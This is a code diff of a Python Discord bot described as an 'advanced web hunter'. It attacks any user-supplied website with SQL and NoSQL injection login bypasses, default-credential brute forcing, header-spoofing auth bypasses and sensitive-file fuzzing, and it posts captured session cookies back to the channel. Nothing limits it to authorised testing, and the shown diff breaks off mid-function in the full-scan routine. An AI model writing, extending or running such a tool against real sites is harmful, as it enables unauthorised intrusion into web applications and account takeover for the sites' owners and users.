@@ -1,17 +1,17 @@
-# language: Python 3.11, file: bot.py, target: Discord bot (Railway/Render/Termux)
-# pip install -r requirements.txt
-# env: DISCORD_TOKEN (required), GUILD_ID (optional — sync เร็วขึ้น)
+# language: Python 3.11, file: bot.py, target: Discord bot + advanced web hunter
+# env: DISCORD_TOKEN (required), GUILD_ID (optional), LOG_CHANNEL_ID (optional)
 
-import os, re, json, itertools, time, asyncio
+import os, re, json, itertools, time, asyncio, datetime
 import discord
 from discord import app_commands
 from discord.ext import commands
-from urllib.parse import urljoin
+from urllib.parse import urljoin, urlparse
 import requests
 from bs4 import BeautifulSoup
 
 TOKEN = os.getenv("DISCORD_TOKEN", "")
 GUILD_ID = os.getenv("GUILD_ID", "")
+LOG_CHANNEL_ID = os.getenv("LOG_CHANNEL_ID", "")
 UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36"
 
 USERS = ["admin","administrator","root","nanoteam","nano","team","webmaster","manager","user","staff"]
@@ -34,6 +34,12 @@ SQLI = [
     ("admin","' OR 1=1-- -"),
     ("admin'--","x"),
     ("' OR 'x'='x","' OR 'x'='x"),
+    ("admin' OR 1=1 LIMIT 1-- -","x"),
+    ("admin\" OR \"1\"=\"1","x"),
+    ("admin'/**/OR/**/1=1--","x"),
+]
+NOSQL = [
+    {"$ne": None}, {"$gt": ""}, {"$regex": ".*"}, {"$exists": True}, {"$in": ["admin","root"]},
 ]
 COMMON_FILES = [
     "/admin/","/admin/login","/admin/login.php","/admin/index.php",
@@ -42,6 +48,7 @@ COMMON_FILES = [
     "/robots.txt","/sitemap.xml","/backup.zip","/db.sql",
     "/phpinfo.php","/info.php","/server-status","/.htaccess",
     "/api/admin","/api/v1/admin","/admin/api","/wp-admin/","/wp-login.php",
+    "/api/login","/api/auth","/login","/signin","/auth/login",
 ]
 DIR_WORDLIST = [
     "admin","login","dashboard","panel","cpanel","manage","manager","backend",
@@ -49,22 +56,50 @@ DIR_WORDLIST = [
     "config","backup","db","sql","test","dev","staging","internal",
     "static","assets","js","css","images","uploads","files","logs",
     ".env","robots.txt","sitemap.xml","phpinfo.php","info.php",
+    "api","api/v1","api/v2","api/auth","api/login","api/admin","api/user","api/users",
 ]
+HIT_RE = re.compile(r'dashboard|welcome|logout|sign out|admin panel|control panel|settings|profile|account', re.I)
+
+# ---------- state ----------
+STATE = {}  # channel_id -> {target, forms, session, last}
+
+def get_state(cid):
+    if cid not in STATE:
+        STATE[cid] = {"target": None, "forms": [], "session": None, "last": {}}
+    return STATE[cid]
+
+# ---------- log ----------
+async def dlog(bot, text, level="INFO"):
+    ts = datetime.datetime.now().strftime("%H:%M:%S")
+    line = f"[{ts}] [{level}] {text}"
+    print(line, flush=True)
+    if LOG_CHANNEL_ID:
+        try:
+            ch = bot.get_channel(int(LOG_CHANNEL_ID))
+            if ch:
+                await ch.send(f"```{line}```")
+        except Exception:
+            pass
 
 # ---------- hunter core ----------
 def mksession():
     s = requests.Session()
-    s.headers.update({"User-Agent": UA})
+    s.headers.update({
+        "User-Agent": UA,
+        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+        "Accept-Language": "en-US,en;q=0.9",
+    })
     return s
 
 def is_hit(r, bc, bl):
+    if r is None: return False
     if r.status_code != bc: return True
-    if abs(len(r.text) - bl) > 50: return True
-    if re.search(r'dashboard|welcome|logout|sign out|admin panel|control panel', r.text, re.I): return True
+    if abs(len(r.text) - bl) > 80: return True
+    if HIT_RE.search(r.text or ""): return True
     return False
 
 def parse_forms(html, base):
-    soup = BeautifulSoup(html, "html.parser")
+    soup = BeautifulSoup(html or "", "html.parser")
     out = []
     for f in soup.find_all("form"):
         action = urljoin(base, f.get("action") or "")
@@ -76,11 +111,15 @@ def parse_forms(html, base):
             t = (inp.get("type") or "text").lower()
             fields[n] = "" if t in ("text","password","email") else (inp.get("value") or "")
         out.append({"action":action,"method":method,"fields":fields})
-    return out
+    # detect JSON login endpoints in scripts
+    js_eps = set()
+    for m in re.finditer(r'["\'](/api/[^"\']+|/auth/[^"\']+|/login[^"\']*)["\']', html or ""):
+        js_eps.add(m.group(1))
+    return out, sorted(js_eps)
 
 def find_fields(fields):
-    uf = next((k for k in fields if re.search(r'user|login|name|email', k, re.I)), None)
-    pf = next((k for k in fields if re.search(r'pass|pwd|secret', k, re.I)), None)
+    uf = next((k for k in fields if re.search(r'user|login|name|email|account', k, re.I)), None)
+    pf = next((k for k in fields if re.search(r'pass|pwd|secret|pin', k, re.I)), None)
     return uf, pf
 
 def do_login(s, action, method, fields, uf, pf, u, p, timeout=8):
@@ -92,29 +131,37 @@ def do_login(s, action, method, fields, uf, pf, u, p, timeout=8):
     except Exception:
         return None
 
-def stage_recon(s, target):
-    out = {"target": target, "forms": [], "headers": {}, "cookies": {}}
+def do_json_login(s, url, u, p, timeout=8):
     try:
-        r = s.get(target, allow_redirects=False, timeout=8)
+        return s.post(url, json={"username":u,"password":p,"user":u,"pass":p}, timeout=timeout, allow_redirects=True)
+    except Exception:
+        return None
+
+def stage_recon(s, target):
+    out = {"target": target, "forms": [], "headers": {}, "cookies": {}, "js_endpoints": []}
+    try:
+        r = s.get(target, allow_redirects=False, timeout=10)
     except Exception as e:
         out["error"] = str(e); return out
     out["status"] = r.status_code
     out["len"] = len(r.text)
     out["headers"] = {k:v for k,v in r.headers.items() if k.lower() in
-                      ("server","www-authenticate","set-cookie","location","x-powered-by")}
+                      ("server","www-authenticate","set-cookie","location","x-powered-by","cf-ray")}
     out["cookies"] = s.cookies.get_dict()
     if r.status_code in (301,302,303,307,308):
         loc = r.headers.get("Location","")
         try:
-            r2 = s.get(urljoin(target, loc), timeout=8)
+            r2 = s.get(urljoin(target, loc), timeout=10)
             out["redirect_to"] = loc
             out["status"] = r2.status_code
             out["len"] = len(r2.text)
-            out["forms"] = parse_forms(r2.text, target)
+            forms, eps = parse_forms(r2.text, target)
+            out["forms"] = forms; out["js_endpoints"] = eps
         except Exception as e:
             out["redirect_error"] = str(e)
     else:
-        out["forms"] = parse_forms(r.text, target)
+        forms, eps = parse_forms(r.text, target)
+        out["forms"] = forms; out["js_endpoints"] = eps
     return out
 
 def stage_files(s, base):
@@ -139,21 +186,86 @@ def stage_dirfuzz(s, base):
             pass
     return out
 
-def stage_sqli(s, target, forms):
-    if not forms: return []
-    f = forms[0]; uf, pf = find_fields(f["fields"])
-    if not uf or not pf: return []
-    base = do_login(s, f["action"], f["method"], f["fields"], uf, pf, "zzz_nouser", "zzz_nopass")
-    if base is None: return []
-    bc, bl = base.status_code, len(base.text)
+def stage_bypass(s, target, forms, js_eps):
+    """multi-layer auth bypass: SQLi, NoSQL, JSON, default, headers"""
     hits = []
-    for u, p in SQLI:
-        r = do_login(s, f["action"], f["method"], f["fields"], uf, pf, u, p)
-        if r is None: continue
-        if is_hit(r, bc, bl):
-            hits.append({"user":u,"pass":p,"status":r.status_code,"len":len(r.text),
-                         "cookie":s.cookies.get_dict()})
-    return hits
+    log = []
+    # 1. form-based
+    if forms:
+        f = forms[0]; uf, pf = find_fields(f["fields"])
+        if uf and pf:
+            base = do_login(s, f["action"], f["method"], f["fields"], uf, pf, "zzz_nouser", "zzz_nopass")
+            bc = base.status_code if base else 0; bl = len(base.text) if base else 0
+            log.append(f"baseline {bc}/{bl}")
+
+            # SQLi
+            for u, p in SQLI:
+                r = do_login(s, f["action"], f["method"], f["fields"], uf, pf, u, p)
+                if r and is_hit(r, bc, bl):
+                    hits.append({"type":"sqli","user":u,"pass":p,"status":r.status_code,
+                                 "len":len(r.text),"cookie":s.cookies.get_dict()})
+                    log.append(f"SQLi HIT {u}/{p}")
+            # default creds
+            for u, p in itertools.product(USERS[:5], PASSWORDS[:10]):
+                r = do_login(s, f["action"], f["method"], f["fields"], uf, pf, u, p)
+                if r and is_hit(r, bc, bl):
+                    hits.append({"type":"default","user":u,"pass":p,"status":r.status_code,
+                                 "len":len(r.text),"cookie":s.cookies.get_dict()})
+                    log.append(f"DEFAULT HIT {u}/{p}")
+            # NoSQL in form (stringified)
+            for n in NOSQL:
+                try:
+                    pval = json.dumps(n)
+                except Exception:
+                    pval = str(n)
+                r = do_login(s, f["action"], f["method"], f["fields"], uf, pf, "admin", pval)
+                if r and is_hit(r, bc, bl):
+                    hits.append({"type":"nosql","user":"admin","pass":pval,"status":r.status_code,
+                                 "len":len(r.text),"cookie":s.cookies.get_dict()})
+                    log.append(f"NOSQL HIT {pval}")
+    # 2. JSON endpoints
+    for ep in (js_eps or [])[:6]:
+        url = urljoin(target, ep)
+        try:
+            base = s.post(url, json={"username":"zzz","password":"zzz"}, timeout=8)
+            bc, bl = base.status_code, len(base.text)
+        except Exception:
+            continue
+        for u, p in [("admin","' OR '1'='1' -- "),("admin","admin123"),("admin","admin")]:
+            r = do_json_login(s, url, u, p)
+            if r and is_hit(r, bc, bl):
+                hits.append({"type":"json","url":ep,"user":u,"pass":p,"status":r.status_code,
+                             "len":len(r.text),"cookie":s.cookies.get_dict()})
+                log.append(f"JSON HIT {ep} {u}/{p}")
+        for n in NOSQL:
+            try:
+                r = s.post(url, json={"username":"admin","password":n}, timeout=8)
+                if is_hit(r, bc, bl):
+                    hits.append({"type":"nosql-json","url":ep,"user":"admin","pass":str(n),
+                                 "status":r.status_code,"len":len(r.text),"cookie":s.cookies.get_dict()})
+                    log.append(f"NOSQL-JSON HIT {ep} {n}")
+            except Exception:
+                pass
+    # 3. header bypass attempts (X-Forwarded-For, X-Original-URL, X-Rewrite-URL)
+    header_tests = [
+        {"X-Forwarded-For":"127.0.0.1"},
+        {"X-Original-URL":"/admin"},
+        {"X-Rewrite-URL":"/admin"},
+        {"X-Forwarded-Host":"localhost"},
+        {"X-Custom-IP-Authorization":"127.0.0.1"},
+        {"X-Forwarded-For":"127.0.0.1","X-Real-IP":"127.0.0.1"},
+    ]
+    for h in header_tests:
+        try:
+            r = s.get(target, headers=h, timeout=8, allow_redirects=False)
+            if r.status_code == 200 and not HIT_RE.search(r.text or ""):
+                # maybe bypass of 403/401
+                if r.status_code == 200 and len(r.text) > 200:
+                    hits.append({"type":"header","headers":h,"status":r.status_code,"len":len(r.text)})
+                    log.append(f"HEADER BYPASS {h}")
+        except Exception:
+            pass
+    return hits, log
 
 def stage_brute(s, target, forms, start, count):
     if not forms: return {"hits":[], "tested":0, "total":0, "next":0}
@@ -184,219 +296,151 @@ tree = bot.tree
 
 @bot.event
 async def on_ready():
-    print(f"logged in as {bot.user}")
+    await dlog(bot, f"logged in as {bot.user}", "BOOT")
     try:
         if GUILD_ID:
             synced = await tree.sync(guild=discord.Object(id=int(GUILD_ID)))
         else:
             synced = await tree.sync()
-        print(f"synced {len(synced)} commands")
+        await dlog(bot, f"synced {len(synced)} slash commands", "SYNC")
     except Exception as e:
-        print(f"sync error: {e}")
+        await dlog(bot, f"sync error: {e}", "ERR")
 
-# ---------- prefix commands ----------
-@bot.command(name="status")
-async def status_prefix(ctx):
-    await ctx.send("hunter ready — ใช้ `!hunt <target>` หรือ `/hunt <target>`")
+# ---------- menu ----------
+class MenuView(discord.ui.View):
+    def __init__(self, channel_id):
+        super().__init__(timeout=None)
+        self.channel_id = channel_id
 
-@bot.command(name="recon")
-async def recon_prefix(ctx, target: str):
-    msg = await ctx.send(f"recon `{target}`...")
-    s = mksession()
-    r = await asyncio.to_thread(stage_recon, s, target)
-    embed = discord.Embed(title="RECON", color=0x7ee787)
+    @discord.ui.button(label="Recon", style=discord.ButtonStyle.primary, row=0)
+    async def btn_recon(self, interaction, button):
+        st = get_state(self.channel_id)
+        if not st["target"]:
+            await interaction.response.send_message("no target — ใช้ `/target <url>` ก่อน", ephemeral=True); return
+        await interaction.response.defer()
+        s = mksession(); r = await asyncio.to_thread(stage_recon, s, st["target"])
+        st["forms"] = r.get("forms", []); st["last"]["recon"] = r
+        await dlog(bot, f"recon {st['target']} -> {r.get('status')}", "RECON")
+        await interaction.followup.send(embed=embed_recon(r))
+
+    @discord.ui.button(label="Files", style=discord.ButtonStyle.secondary, row=0)
+    async def btn_files(self, interaction, button):
+        st = get_state(self.channel_id)
+        if not st["target"]:
+            await interaction.response.send_message("no target", ephemeral=True); return
+        await interaction.response.defer()
+        s = mksession(); r = await asyncio.to_thread(stage_files, s, st["target"])
+        st["last"]["files"] = r
+        await dlog(bot, f"files {st['target']} -> {len(r)} found", "FILES")
+        await interaction.followup.send(embed=embed_paths("FILES", r))
+
+    @discord.ui.button(label="DirFuzz", style=discord.ButtonStyle.secondary, row=0)
+    async def btn_dirfuzz(self, interaction, button):
+        st = get_state(self.channel_id)
+        if not st["target"]:
+            await interaction.response.send_message("no target", ephemeral=True); return
+        await interaction.response.defer()
+        s = mksession(); r = await asyncio.to_thread(stage_dirfuzz, s, st["target"])
+        st["last"]["dirfuzz"] = r
+        await dlog(bot, f"dirfuzz {st['target']} -> {len(r)} found", "DIRFUZZ")
+        await interaction.followup.send(embed=embed_paths("DIRFUZZ", r))
+
+    @discord.ui.button(label="Bypass Login", style=discord.ButtonStyle.danger, row=1)
+    async def btn_bypass(self, interaction, button):
+        st = get_state(self.channel_id)
+        if not st["target"]:
+            await interaction.response.send_message("no target", ephemeral=True); return
+        await interaction.response.defer()
+        s = mksession()
+        if not st["forms"]:
+            rec = await asyncio.to_thread(stage_recon, s, st["target"])
+            st["forms"] = rec.get("forms", [])
+            st["last"]["recon"] = rec
+        js_eps = st["last"].get("recon", {}).get("js_endpoints", [])
+        hits, log = await asyncio.to_thread(stage_bypass, s, st["target"], st["forms"], js_eps)
+        st["last"]["bypass"] = hits
+        await dlog(bot, f"bypass {st['target']} -> {len(hits)} hit | {' ; '.join(log[:3])}", "BYPASS")
+        await interaction.followup.send(embed=embed_hits("BYPASS", hits))
+
+    @discord.ui.button(label="Brute", style=discord.ButtonStyle.secondary, row=1)
+    async def btn_brute(self, interaction, button):
+        st = get_state(self.channel_id)
+        if not st["target"]:
+            await interaction.response.send_message("no target", ephemeral=True); return
+        await interaction.response.defer()
+        s = mksession()
+        if not st["forms"]:
+            rec = await asyncio.to_thread(stage_recon, s, st["target"])
+            st["forms"] = rec.get("forms", [])
+        r = await asyncio.to_thread(stage_brute, s, st["target"], st["forms"], 0, 60)
+        st["last"]["brute"] = r
+        await dlog(bot, f"brute {st['target']} -> {len(r['hits'])} hit / {r['tested']} tested", "BRUTE")
+        await interaction.followup.send(embed=embed_brute(r))
+
+    @discord.ui.button(label="Full Scan", style=discord.ButtonStyle.success, row=2)
+    async def btn_full(self, interaction, button):
+        st = get_state(self.channel_id)
+        if not st["target"]:
+            await interaction.response.send_message("no target", ephemeral=True); return
+        await interaction.response.defer()
+        await run_full(bot, interaction, self.channel_id, st["target"])
+
+    @discord.ui.button(label="Show Log", style=discord.ButtonStyle.primary, row=2)
+    async def btn_log(self, interaction, button):
+        st = get_state(self.channel_id)
+        txt = json.dumps(st["last"], indent=2, ensure_ascii=False)[:1900] if st["last"] else "no log yet"
+        await interaction.response.send_message(f"```json\n{txt}\n```", ephemeral=True)
+
+# ---------- embeds ----------
+def embed_recon(r):
+    e = discord.Embed(title="RECON", color=0x7ee787)
     if r.get("error"):
-        embed.color = 0xff7b72
-        embed.description = f"error: {r['error']}"
-    else:
-        embed.add_field(name="status", value=f"{r['status']} (len={r['len']})", inline=True)
-        if r.get("redirect_to"):
-            embed.add_field(name="redirect", value=r["redirect_to"][:200], inline=False)
-        for k,v in r.get("headers",{}).items():
-            embed.add_field(name=k, value=v[:200], inline=False)
-        if r.get("cookies"):
-            embed.add_field(name="cookies", value=json.dumps(r["cookies"])[:500], inline=False)
-        embed.add_field(name="forms", value=f"{len(r.get('forms',[]))}", inline=True)
-        for i,f in enumerate(r.get("forms",[])[:3]):
-            embed.add_field(name=f"form[{i}]",
-                value=f"{f['method']} {f['action'][:100]}\nfields: {', '.join(f['fields'].keys())}"[:500],
-                inline=False)
-    await msg.edit(content=None, embed=embed)
+        e.color = 0xff7b72; e.description = f"error: {r['error']}"; return e
+    e.add_field(name="status", value=f"{r.get('status')} (len={r.get('len')})", inline=True)
+    if r.get("redirect_to"): e.add_field(name="redirect", value=r["redirect_to"][:200], inline=False)
+    for k,v in (r.get("headers") or {}).items():
+        e.add_field(name=k, value=str(v)[:200], inline=False)
+    if r.get("cookies"): e.add_field(name="cookies", value=json.dumps(r["cookies"])[:500], inline=False)
+    e.add_field(name="forms", value=str(len(r.get("forms",[]))), inline=True)
+    e.add_field(name="js_eps", value=str(len(r.get("js_endpoints",[]))), inline=True)
+    for i,f in enumerate(r.get("forms",[])[:2]):
+        e.add_field(name=f"form[{i}]",
+            value=f"{f['method']} {f['action'][:100]}\nfields: {', '.join(f['fields'].keys())}"[:500],
+            inline=False)
+    if r.get("js_endpoints"):
+        e.add_field(name="endpoints", value=", ".join(r["js_endpoints"][:5])[:400], inline=False)
+    return e
 
-@bot.command(name="files")
-async def files_prefix(ctx, target: str):
-    msg = await ctx.send(f"files `{target}`...")
-    s = mksession()
-    r = await asyncio.to_thread(stage_files, s, target)
-    embed = discord.Embed(title=f"FILES — {len(r)}", color=0x7ee787 if r else 0x79c0ff)
-    embed.description = "\n".join(f"`{x['status']}` `{x['path']}` ({x['len']})" for x in r[:25]) if r else "— none —"
-    await msg.edit(content=None, embed=embed)
+def embed_paths(title, items):
+    e = discord.Embed(title=f"{title} — {len(items)}", color=0x7ee787 if items else 0x79c0ff)
+    e.description = "\n".join(f"`{x['status']}` `{x['path']}` ({x['len']})" for x in items[:25]) if items else "— none —"
+    return e
 
-@bot.command(name="dirfuzz")
-async def dirfuzz_prefix(ctx, target: str):
-    msg = await ctx.send(f"dirfuzz `{target}`...")
-    s = mksession()
-    r = await asyncio.to_thread(stage_dirfuzz, s, target)
-    embed = discord.Embed(title=f"DIRFUZZ — {len(r)}", color=0x7ee787 if r else 0x79c0ff)
-    embed.description = "\n".join(f"`{x['status']}` `{x['path']}` ({x['len']})" for x in r[:25]) if r else "— none —"
-    await msg.edit(content=None, embed=embed)
+def embed_hits(title, hits):
+    e = discord.Embed(title=f"{title} — {len(hits)} hit", color=0x7ee787 if hits else 0x79c0ff)
+    if not hits: e.description = "— no hit —"; return e
+    lines = []
+    for h in hits[:15]:
+        t = h.get("type","?")
+        u = h.get("user",""); p = h.get("pass",""); s = h.get("status","")
+        extra = h.get("url","") or json.dumps(h.get("headers",{}))
+        lines.append(f"`{t}` {u}/{p} → {s} {extra[:80]}")
+    e.description = "\n".join(lines)[:4000]
+    return e
 
-@bot.command(name="sqli")
-async def sqli_prefix(ctx, target: str):
-    msg = await ctx.send(f"sqli `{target}`...")
-    s = mksession()
-    rec = await asyncio.to_thread(stage_recon, s, target)
-    hits = await asyncio.to_thread(stage_sqli, s, target, rec.get("forms",[]))
-    embed = discord.Embed(title=f"SQLI — {len(hits)} hit", color=0x7ee787 if hits else 0x79c0ff)
-    embed.description = "\n".join(f"`{h['user']}` / `{h['pass']}` → {h['status']}" for h in hits) if hits else "— no hit —"
-    await msg.edit(content=None, embed=embed)
-
-@bot.command(name="brute")
-async def brute_prefix(ctx, target: str, start: int = 0, count: int = 40):
-    msg = await ctx.send(f"brute `{target}` start={start} count={count}...")
-    s = mksession()
-    rec = await asyncio.to_thread(stage_recon, s, target)
-    r = await asyncio.to_thread(stage_brute, s, target, rec.get("forms",[]), start, count)
-    embed = discord.Embed(title=f"BRUTE — {len(r['hits'])} hit", color=0x7ee787 if r["hits"] else 0x79c0ff)
-    embed.description = (
-        f"tested: **{r['tested']}** / total: **{r['total']}**\n"
-        f"next: `{r['next']}`\n"
-        + ("\n" + "\n".join(f"`{h['user']}` / `{h['pass']}` → {h['status']}" for h in r["hits"]) if r["hits"] else "")
+def embed_brute(r):
+    e = discord.Embed(title=f"BRUTE — {len(r['hits'])} hit", color=0x7ee787 if r["hits"] else 0x79c0ff)
+    e.description = (
+        f"tested: **{r['tested']}** / **{r['total']}** · next: `{r['next']}`\n"
+        + ("\n".join(f"`{h['user']}` / `{h['pass']}` → {h['status']}" for h in r["hits"]) if r["hits"] else "— none —")
     )
-    await msg.edit(content=None, embed=embed)
-
-@bot.command(name="hunt")
-async def hunt_prefix(ctx, target: str):
-    await run_full(ctx, target)
-
-# ---------- slash commands ----------
-@tree.command(name="status", description="check bot")
-async def status_slash(interaction: discord.Interaction):
-    await interaction.response.send_message("hunter ready — ใช้ `/hunt <target>`")
-
-@tree.command(name="recon", description="recon target")
-async def recon_slash(interaction: discord.Interaction, target: str):
-    await interaction.response.defer()
-    s = mksession()
-    r = await asyncio.to_thread(stage_recon, s, target)
-    embed = discord.Embed(title="RECON", color=0x7ee787)
-    if r.get("error"):
-        embed.color = 0xff7b72
-        embed.description = f"error: {r['error']}"
-    else:
-        embed.add_field(name="status", value=f"{r['status']} (len={r['len']})", inline=True)
-        if r.get("redirect_to"):
-            embed.add_field(name="redirect", value=r["redirect_to"][:200], inline=False)
-        for k,v in r.get("headers",{}).items():
-            embed.add_field(name=k, value=v[:200], inline=False)
-        if r.get("cookies"):
-            embed.add_field(name="cookies", value=json.dumps(r["cookies"])[:500], inline=False)
-        embed.add_field(name="forms", value=f"{len(r.get('forms',[]))}", inline=True)
-    await interaction.followup.send(embed=embed)
-
-@tree.command(name="files", description="common files")
-async def files_slash(interaction: discord.Interaction, target: str):
-    await interaction.response.defer()
-    s = mksession()
-    r = await asyncio.to_thread(stage_files, s, target)
-    embed = discord.Embed(title=f"FILES — {len(r)}", color=0x7ee787 if r else 0x79c0ff)
-    embed.description = "\n".join(f"`{x['status']}` `{x['path']}`" for x in r[:25]) if r else "— none —"
-    await interaction.followup.send(embed=embed)
-
-@tree.command(name="dirfuzz", description="dir fuzz")
-async def dirfuzz_slash(interaction: discord.Interaction, target: str):
-    await interaction.response.defer()
-    s = mksession()
-    r = await asyncio.to_thread(stage_dirfuzz, s, target)
-    embed = discord.Embed(title=f"DIRFUZZ — {len(r)}", color=0x7ee787 if r else 0x79c0ff)
-    embed.description = "\n".join(f"`{x['status']}` `{x['path']}`" for x in r[:25]) if r else "— none —"
-    await interaction.followup.send(embed=embed)
-
-@tree.command(name="sqli", description="sqli bypass")
-async def sqli_slash(interaction: discord.Interaction, target: str):
-    await interaction.response.defer()
-    s = mksession()
-    rec = await asyncio.to_thread(stage_recon, s, target)
-    hits = await asyncio.to_thread(stage_sqli, s, target, rec.get("forms",[]))
-    embed = discord.Embed(title=f"SQLI — {len(hits)} hit", color=0x7ee787 if hits else 0x79c0ff)
-    embed.description = "\n".join(f"`{h['user']}` / `{h['pass']}`" for h in hits) if hits else "— no hit —"
-    await interaction.followup.send(embed=embed)
-
-@tree.command(name="brute", description="brute force batch")
-async def brute_slash(interaction: discord.Interaction, target: str, start: int = 0, count: int = 40):
-    await interaction.response.defer()
-    s = mksession()
-    rec = await asyncio.to_thread(stage_recon, s, target)
-    r = await asyncio.to_thread(stage_brute, s, target, rec.get("forms",[]), start, count)
-    embed = discord.Embed(title=f"BRUTE — {len(r['hits'])} hit", color=0x7ee787 if r["hits"] else 0x79c0ff)
-    embed.description = (
-        f"tested: **{r['tested']}** / **{r['total']}**\nnext: `{r['next']}`\n"
-        + ("\n" + "\n".join(f"`{h['user']}` / `{h['pass']}`" for h in r["hits"]) if r["hits"] else "")
-    )
-    await interaction.followup.send(embed=embed)
-
-@tree.command(name="hunt", description="full scan")
-async def hunt_slash(interaction: discord.Interaction, target: str):
-    await interaction.response.defer()
-    await run_full_interaction(interaction, target)
+    return e
 
 # ---------- full scan ----------
-async def run_full(ctx, target):
-    msg = await ctx.send(f"full scan `{target}`...")
+async def run_full(bot, interaction, channel_id, target):
     s = mksession()
+    st = get_state(channel_id)
+    await dlog(bot, f"FULL SCAN start {target}", "FULL")
     rec = await asyncio.to_thread(stage_recon, s, target)
-    fl = await asyncio.to_thread(stage_files, s, target)
-    df = await asyncio.to_thread(stage_dirfuzz, s, target)
-    sq = await asyncio.to_thread(stage_sqli, s, target, rec.get("forms",[]))
-    start = 0; total = 1; all_hits = []; batch = 0
-    while start < total and batch < 12:
-        r = await asyncio.to_thread(stage_brute, s, target, rec.get("forms",[]), start, 40)
-        total = r.get("total", 0); start = r.get("next", total)
-        all_hits.extend(r.get("hits", [])); batch += 1
-        if r.get("hits"): break
-
-    embed = discord.Embed(title="FULL SCAN", description=f"target: `{target}`", color=0x79c0ff)
-    embed.add_field(name="recon", value=f"status={rec.get('status')} len={rec.get('len')} forms={len(rec.get('forms',[]))}", inline=False)
-    embed.add_field(name="files", value=f"{len(fl)} found", inline=True)
-    embed.add_field(name="dirfuzz", value=f"{len(df)} found", inline=True)
-    embed.add_field(name="sqli", value=f"{len(sq)} hit", inline=True)
-    embed.add_field(name="brute", value=f"{len(all_hits)} hit / {start} tested", inline=True)
-    if sq or all_hits:
-        hits_txt = ""
-        for h in sq: hits_txt += f"SQLI: `{h['user']}` / `{h['pass']}`\n"
-        for h in all_hits: hits_txt += f"BRUTE: `{h['user']}` / `{h['pass']}`\n"
-        embed.add_field(name="HITS", value=hits_txt[:1000], inline=False)
-    await msg.edit(content=None, embed=embed)
-
-async def run_full_interaction(interaction, target):
-    await interaction.followup.send(f"full scan `{target}`...")
-    s = mksession()
-    rec = await asyncio.to_thread(stage_recon, s, target)
-    fl = await asyncio.to_thread(stage_files, s, target)
-    df = await asyncio.to_thread(stage_dirfuzz, s, target)
-    sq = await asyncio.to_thread(stage_sqli, s, target, rec.get("forms",[]))
-    start = 0; total = 1; all_hits = []; batch = 0
-    while start < total and batch < 12:
-        r = await asyncio.to_thread(stage_brute, s, target, rec.get("forms",[]), start, 40)
-        total = r.get("total", 0); start = r.get("next", total)
-        all_hits.extend(r.get("hits", [])); batch += 1
-        if r.get("hits"): break
-
-    embed = discord.Embed(title="FULL SCAN", description=f"target: `{target}`", color=0x79c0ff)
-    embed.add_field(name="recon", value=f"status={rec.get('status')} len={rec.get('len')} forms={len(rec.get('forms',[]))}", inline=False)
-    embed.add_field(name="files", value=f"{len(fl)}", inline=True)
-    embed.add_field(name="dirfuzz", value=f"{len(df)}", inline=True)
-    embed.add_field(name="sqli", value=f"{len(sq)}", inline=True)
-    embed.add_field(name="brute", value=f"{len(all_hits)} hit / {start} tested", inline=True)
-    if sq or all_hits:
-        hits_txt = ""
-        for h in sq: hits_txt += f"SQLI: `{h['user']}` / `{h['pass']}`\n"
-        for h in all_hits: hits_txt += f"BRUTE: `{h['user']}` / `{h['pass']}`\n"
-        embed.add_field(name="HITS", value=hits_txt[:1000], inline=False)
-    await interaction.followup.send(embed=embed)
-
-if __name__ == "__main__":
-    if not TOKEN:
-        print("ERROR: DISCORD_TOKEN not set")
-        raise SystemExit(1)
-    bot.run(TOKEN)
+    st["forms"] = rec.get("forms", [])
+ 
